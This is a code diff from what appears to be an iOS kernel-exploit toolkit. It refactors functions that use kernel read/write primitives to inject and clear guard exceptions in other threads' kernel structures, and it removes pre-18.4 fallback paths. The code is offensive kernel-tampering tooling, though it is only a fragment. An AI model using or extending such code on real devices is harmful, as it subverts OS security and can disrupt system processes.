@@ -15,7 +15,7 @@
 #import "../kexploit/kutils.h"
 #import "../kexploit/krw.h"
 #import "../kexploit/ksafe.h"
-#import "../kexploit/kexploit_opa334.h"
+#import "../kexploit/kernel_session.h"
 #import "../kexploit/offsets.h"
 #import "../kexploit/terminus_backend.h"
 
@@ -42,10 +42,7 @@
 // DarkSword and pick the Terminus carrier per qword here.
 static int thread_write_qword_compat(uint64_t addr, uint64_t value)
 {
-    if (!terminus_backend_is_active()) {
-        kwrite64(addr, value);
-        return 0;
-    }
+    if (!terminus_backend_is_active()) return -1;
     if ((value & 0xffffffffULL) && (value >> 32)) {
         return terminus_backend_kmax64(addr, value);
     }
@@ -54,10 +51,7 @@ static int thread_write_qword_compat(uint64_t addr, uint64_t value)
 
 static int thread_write_u32_compat(uint64_t addr, uint32_t value)
 {
-    if (!terminus_backend_is_active()) {
-        kwrite32(addr, value);
-        return 0;
-    }
+    if (!terminus_backend_is_active()) return -1;
     // 8-byte read-modify-write: preserve the neighboring 32-bit lane, then
     // choose max vs exact for the resulting qword.
     uint64_t aligned = addr & ~7ULL;
@@ -82,7 +76,7 @@ bool inject_guard_exception(uint64_t thread, uint64_t code)
     // pre-write state, write, then VERIFY every field — on any mismatch,
     // restore the pre-write values and report failure loudly, so a partial
     // arm can never persist.
-    if(SYSTEM_VERSION_GREATER_THAN_OR_EQUAL_TO(@"18.4")) {
+    {
         uint32_t oldReason = kread32(thread + off_thread_mach_exc_info_os_reason);
         uint32_t oldType   = kread32(thread + off_thread_mach_exc_info_exception_type);
         uint64_t oldCode   = kread64(thread + off_thread_mach_exc_info_code);
@@ -144,31 +138,12 @@ bool inject_guard_exception(uint64_t thread, uint64_t code)
             printf("[%s:%d] PARTIAL-WRITE ROLLBACK on thread %#llx — verify "
                    "failed (thread freed mid-arm?); pre-write state restored\n",
                    __FUNCTION__, __LINE__, thread);
-            if (terminus_backend_is_active()) {
+            {
                 thread_write_qword_compat(
                     thread + off_thread_mach_exc_info_os_reason,
                     ((uint64_t)oldType << 32) | oldReason);
-            } else {
-                thread_write_u32_compat(thread + off_thread_mach_exc_info_os_reason, oldReason);
-                thread_write_u32_compat(thread + off_thread_mach_exc_info_exception_type, oldType);
             }
             thread_write_qword_compat(thread + off_thread_mach_exc_info_code, oldCode);
-            thread_write_u32_compat(thread + off_thread_ast, oldAst);
-            return false;
-        }
-    } else {
-        uint64_t oldCode = kread64(thread + off_thread_guard_exc_info_code);
-        uint32_t oldAst  = kread32(thread + off_thread_ast);
-
-        thread_write_qword_compat(thread + off_thread_guard_exc_info_code, code);
-        thread_write_u32_compat(thread + off_thread_ast, oldAst | AST_GUARD);
-
-        if (kread64(thread + off_thread_guard_exc_info_code) != code ||
-            !(kread32(thread + off_thread_ast) & AST_GUARD)) {
-            printf("[%s:%d] PARTIAL-WRITE ROLLBACK on thread %#llx — verify "
-                   "failed (thread freed mid-arm?); pre-write state restored\n",
-                   __FUNCTION__, __LINE__, thread);
-            thread_write_qword_compat(thread + off_thread_guard_exc_info_code, oldCode);
             thread_write_u32_compat(thread + off_thread_ast, oldAst);
             return false;
         }
@@ -193,8 +168,7 @@ bool clear_guard_exception(uint64_t thread)
         return false;
     }
     uint32_t span = MAX(off_thread_ast + 4,
-                    MAX(off_thread_mach_exc_info_code + 8,
-                        off_thread_guard_exc_info_code + 8));
+                    off_thread_mach_exc_info_code + 8);
     // The ksafe map is a snapshot taken when it was brought up (e.g. by the
     // Process Viewer). A thread created after that -- like the SpringBoard
     // threads armed for a later File Browser unlock -- reads as "not mapped"
@@ -251,19 +225,14 @@ bool clear_guard_exception(uint64_t thread)
                __FUNCTION__, __LINE__, thread, astAfter);
     }
 
-    if(SYSTEM_VERSION_GREATER_THAN_OR_EQUAL_TO(@"18.4")) {
+    {
         if(kread32(thread + off_thread_mach_exc_info_os_reason) == OS_REASON_GUARD && kread32(thread + off_thread_mach_exc_info_exception_type) == 0) {
-            if (terminus_backend_is_active()) {
+            {
                 thread_write_qword_compat(
                     thread + off_thread_mach_exc_info_os_reason, 0);
-            } else {
-                thread_write_u32_compat(thread + off_thread_mach_exc_info_os_reason, 0);
-                thread_write_u32_compat(thread + off_thread_mach_exc_info_exception_type, 0);
             }
             thread_write_qword_compat(thread + off_thread_mach_exc_info_code, 0);
         }
-    } else {
-        thread_write_qword_compat(thread + off_thread_guard_exc_info_code, 0);
     }
     return cleared;
 }
